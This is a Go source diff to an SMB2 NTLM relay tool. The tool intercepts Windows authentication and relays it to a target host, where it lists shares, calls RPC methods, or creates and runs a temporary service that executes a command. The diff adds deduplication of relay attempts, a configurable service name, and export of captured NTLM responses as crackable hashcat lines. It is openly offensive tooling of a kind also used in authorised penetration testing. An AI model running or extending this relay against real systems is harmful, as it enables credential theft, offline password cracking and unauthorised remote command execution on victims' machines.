@@ -17,6 +17,7 @@ import (
 	smb2transport "github.com/TheManticoreProject/Manticore/network/dcerpc/v5/transport/smb2"
 	"github.com/TheManticoreProject/Manticore/network/dcerpc/v5/transport/tcp"
 	smbtransport "github.com/TheManticoreProject/Manticore/network/smb/common/transport"
+	smb1server "github.com/TheManticoreProject/Manticore/network/smb/smb_v10/server"
 	smb2client "github.com/TheManticoreProject/Manticore/network/smb/smb_v20/client"
 	smb2server "github.com/TheManticoreProject/Manticore/network/smb/smb_v20/server"
 	"github.com/TheManticoreProject/Manticore/windows/guid"
@@ -26,12 +27,14 @@ import (
 
 // RelayEvent is one relay attempt recorded by the sensor.
 type RelayEvent struct {
-	Timestamp time.Time `json:"timestamp"`
-	Client    string    `json:"client"`
-	Identity  string    `json:"identity"`
-	Action    string    `json:"action"`
-	Result    string    `json:"result"`
-	Error     string    `json:"error,omitempty"`
+	Timestamp   time.Time `json:"timestamp"`
+	Client      string    `json:"client"`
+	Identity    string    `json:"identity"`
+	Action      string    `json:"action"`
+	Result      string    `json:"result"`
+	Error       string    `json:"error,omitempty"`
+	HashcatLine string    `json:"hashcat_line,omitempty"`
+	HashcatMode int       `json:"hashcat_mode,omitempty"`
 }
 
 // RelayOptions configures an SMB2 NTLM relay listener.
@@ -56,6 +59,15 @@ type RelayOptions struct {
 	// AuthorizePort, when set, revalidates the selected RPC target port before
 	// the outbound DCE/RPC connection is opened.
 	AuthorizePort func(host string, port int) error
+	// NoDedup disables per-relay deduplication of (domain, username, target)
+	// attempts. By default duplicate identities are not relayed twice.
+	NoDedup bool
+	// ServiceName is the temporary Windows service created by the exec action;
+	// default AdioeRelay. Manticore's CreateAndRun removes it after execution.
+	ServiceName string
+	// ExportHashes includes crackable NTLM hashcat 5500/5600 lines on emitted
+	// RelayEvents using Manticore's Credential.Hashcat. Off by default.
+	ExportHashes bool
 }
 
 var resolveEPM = epm.ResolveTCP
@@ -69,6 +81,9 @@ type Relay struct {
 	closeOnce sync.Once
 	statesMu  sync.Mutex
 	states    map[*spnego.AcceptContext]*relayState
+	dedupMu   sync.Mutex
+	dedup     map[string]bool
+	noDedup   bool
 }
 
 // Err reports runtime listener errors.
@@ -134,6 +149,25 @@ func (r *Relay) dropState(accept *spnego.AcceptContext, state *relayState) {
 	}
 	r.statesMu.Unlock()
 	closeRelayState(state)
+}
+
+// duplicateAttempt records (domain, username, target) and reports whether the
+// tuple was already attempted. When NoDedup is set it always returns false.
+func (r *Relay) duplicateAttempt(domain, username, target string) bool {
+	if r == nil || r.noDedup {
+		return false
+	}
+	key := strings.ToLower(strings.TrimSpace(domain)) + `\` + strings.ToLower(strings.TrimSpace(username)) + "@" + strings.ToLower(strings.TrimSpace(target))
+	r.dedupMu.Lock()
+	defer r.dedupMu.Unlock()
+	if r.dedup == nil {
+		r.dedup = map[string]bool{}
+	}
+	if r.dedup[key] {
+		return true
+	}
+	r.dedup[key] = true
+	return false
 }
 
 func (r *Relay) reapIdle(cutoff time.Duration) {
@@ -208,10 +242,21 @@ func StartRelay(opts RelayOptions) (*Relay, error) {
 		errCh:    make(chan error, 1),
 		done:     make(chan struct{}),
 		states:   map[*spnego.AcceptContext]*relayState{},
+		dedup:    map[string]bool{},
+		noDedup:  opts.NoDedup,
 	}
-	record := func(client, identity, result, errText string) {
+	targetPort := opts.TargetPort
+	if opts.Transport == "rpc" {
+		targetPort = opts.RPCPort
+	}
+	targetLabel := net.JoinHostPort(opts.TargetHost, fmt.Sprint(targetPort))
+	serviceName := strings.TrimSpace(opts.ServiceName)
+	if serviceName == "" {
+		serviceName = "AdioeRelay"
+	}
+	emit := func(client, identity, result, errText, hashLine string, hashMode int) {
 		if opts.OnEvent != nil {
-			opts.OnEvent(RelayEvent{Timestamp: time.Now().UTC(), Client: client, Identity: identity, Action: opts.Action, Result: result, Error: errText})
+			opts.OnEvent(RelayEvent{Timestamp: time.Now().UTC(), Client: client, Identity: identity, Action: opts.Action, Result: result, Error: errText, HashcatLine: hashLine, HashcatMode: hashMode})
 		}
 	}
 	srv, err := smb2server.NewServer(smb2server.Config{
@@ -277,19 +322,37 @@ func StartRelay(opts RelayOptions) (*Relay, error) {
 				target, rpcTarget, sid := state.target, state.rpc, state.sid
 				state.mu.Unlock()
 				identity := domain + "\\" + username
+				if relay.duplicateAttempt(domain, username, targetLabel) {
+					emit("", identity, "duplicate skipped", "", "", 0)
+					return [16]byte{}, false
+				}
+				hashLine, hashMode := "", 0
+				if opts.ExportHashes && accept.Authenticate != nil {
+					_, _, workstation := accept.Identity()
+					cred := smb1server.Credential{
+						Time: time.Now(), RemoteAddr: nil,
+						Domain: domain, Username: username, Workstation: workstation,
+						ServerChallenge: accept.ServerChallenge,
+						LmResponse:      accept.Authenticate.LmChallengeResponse,
+						NtResponse:      accept.Authenticate.NtChallengeResponse,
+					}
+					if line, mode, err := cred.Hashcat(); err == nil {
+						hashLine, hashMode = line, mode
+					}
+				}
 				if opts.Transport == "rpc" {
 					if rpcTarget == nil {
 						return [16]byte{}, false
 					}
 					if err := rpcTarget.BindRelayAuthenticate(accept.RawAuthenticateToken); err != nil {
-						record("", identity, "authentication failed", err.Error())
+						emit("", identity, "authentication failed", err.Error(), hashLine, hashMode)
 						return [16]byte{}, false
 					}
 					resp, err := rpcTarget.Call(opts.Opnum, opts.Stub)
 					if err != nil {
-						record("", identity, "RPC call failed", err.Error())
+						emit("", identity, "RPC call failed", err.Error(), hashLine, hashMode)
 					} else {
-						record("", identity, fmt.Sprintf("RPC opnum %d returned %d bytes", opts.Opnum, len(resp)), "")
+						emit("", identity, fmt.Sprintf("RPC opnum %d returned %d bytes", opts.Opnum, len(resp)), "", hashLine, hashMode)
 					}
 					return [16]byte{}, false
 				}
@@ -297,14 +360,14 @@ func StartRelay(opts RelayOptions) (*Relay, error) {
 					return [16]byte{}, false
 				}
 				if err := target.SessionSetupAuthenticateBlob(sid, accept.RawAuthenticateToken); err != nil {
-					record("", identity, "authentication failed", err.Error())
+					emit("", identity, "authentication failed", err.Error(), hashLine, hashMode)
 					return [16]byte{}, false
 				}
-				result, err := performRelayAction(target, opts.Action, opts.Command)
+				result, err := performRelayAction(target, opts.Action, opts.Command, serviceName)
 				if err != nil {
-					record("", identity, "action failed", err.Error())
+					emit("", identity, "action failed", err.Error(), hashLine, hashMode)
 				} else {
-					record("", identity, result, "")
+					emit("", identity, result, "", hashLine, hashMode)
 				}
 				return [16]byte{}, false
 			}
@@ -348,7 +411,7 @@ func (d relayPipeDialer) RPCTransport(pipe string) (transport.Transport, error) 
 	return smb2transport.New(d.target, pipe), nil
 }
 
-func performRelayAction(target *smb2client.Client, action, command string) (string, error) {
+func performRelayAction(target *smb2client.Client, action, command, serviceName string) (string, error) {
 	switch action {
 	case "shares":
 		if err := target.TreeConnect("IPC$"); err != nil {
@@ -382,10 +445,13 @@ func performRelayAction(target *smb2client.Client, action, command string) (stri
 			return "", err
 		}
 		defer scm.Close()
-		if err := scm.CreateAndRun("AdioeRelay", command); err != nil {
+		if strings.TrimSpace(serviceName) == "" {
+			serviceName = "AdioeRelay"
+		}
+		if err := scm.CreateAndRun(serviceName, command); err != nil {
 			return "", err
 		}
-		return "relayed service execution completed", nil
+		return fmt.Sprintf("relayed service execution completed (%s removed)", serviceName), nil
 	}
 	return "", fmt.Errorf("unsupported relay action")
 }
